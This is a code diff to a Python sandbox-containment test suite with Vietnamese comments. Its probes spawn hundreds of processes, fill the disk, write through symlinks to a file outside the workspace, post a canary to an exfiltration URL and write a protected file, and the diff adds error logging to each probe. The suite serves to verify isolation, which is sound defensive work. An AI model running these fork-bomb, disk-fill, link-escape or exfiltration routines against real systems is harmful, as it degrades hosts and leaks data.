@@ -22,7 +22,12 @@ def fork_probe(n: int = 500) -> str:
         for _ in range(n):
             procs.append(subprocess.Popen(["sleep", "5"]))
         return "LEAKED"                                  # tạo đủ n process → không có giới hạn
-    except OSError:                                      # EAGAIN: Resource temporarily unavailable
+    except OSError as exc:                                      # EAGAIN: Resource temporarily unavailable
+        print(
+            f"fork_bomb: errno={exc.errno} "
+            f"started={len(procs)}/{n}: {exc}",
+            file=sys.stderr,
+        )
         return "blocked"
     finally:
         for p in procs:
@@ -65,22 +70,33 @@ def disk_probe(mb: int = 256, path: str | None = None) -> str:
                 f.write(os.urandom(1 << 20))
                 f.flush()
         return "LEAKED"
-    except OSError as e:
-        if e.errno in (errno.ENOSPC, errno.EDQUOT, errno.EFBIG):   # hết chỗ, hết quota, vượt ulimit -f
+    except OSError as exc:
+        print(
+            f"disk_fill: errno={exc.errno} path={path!r}: {exc}",
+            file=sys.stderr,
+        )
+        if exc.errno in (errno.ENOSPC, errno.EDQUOT, errno.EFBIG):
             return "blocked"
-        return f"error: {e}"
+        return f"error: {exc}"
     finally:
         if not existed and os.path.isfile(path):
             os.remove(path)
 
 
 def _write_through(make_link, link: str) -> str:
+    stage = "create_link"
     try:
         make_link(OUTSIDE, link)
-        with open(link, "a") as f:
-            f.write("x")                                 # ghi xuyên link → chạm file ngoài workspace
+        stage = "write_target"
+        with open(link, "a") as file:
+            file.write("x")
         return "LEAKED"
-    except OSError:
+    except OSError as exc:
+        print(
+            f"{make_link.__name__}: stage={stage} errno={exc.errno} "
+            f"link={link!r}: {exc}",
+            file=sys.stderr,
+        )
         return "blocked"
     finally:
         if os.path.lexists(link):
@@ -102,7 +118,13 @@ def exfil_probe(canary: str) -> str:
     try:
         urllib.request.urlopen(EXFIL_URL, data=canary.encode(), timeout=3)
         return "LEAKED"
-    except OSError:
+    except OSError as exc:
+        reason = getattr(exc, "reason", exc)
+        print(
+            f"exfiltration: http={getattr(exc, 'code', None)} "
+            f"errno={getattr(reason, 'errno', None)}: {exc}",
+            file=sys.stderr,
+        )
         return "blocked"
 
 def protected_file_probe() -> str:
@@ -112,8 +134,11 @@ def protected_file_probe() -> str:
         with os.fdopen(fd, "wb") as fixture:
             fixture.write(b"1")
     except OSError as exc:
+        print(
+            f"protected_file_write: errno={exc.errno}: {exc}",
+            file=sys.stderr,
+        )
         if exc.errno in (errno.EPERM, errno.EACCES):
-            print(f"protected_file_write: {exc}", file=sys.stderr)
             return "blocked"
         raise
     return "LEAKED"
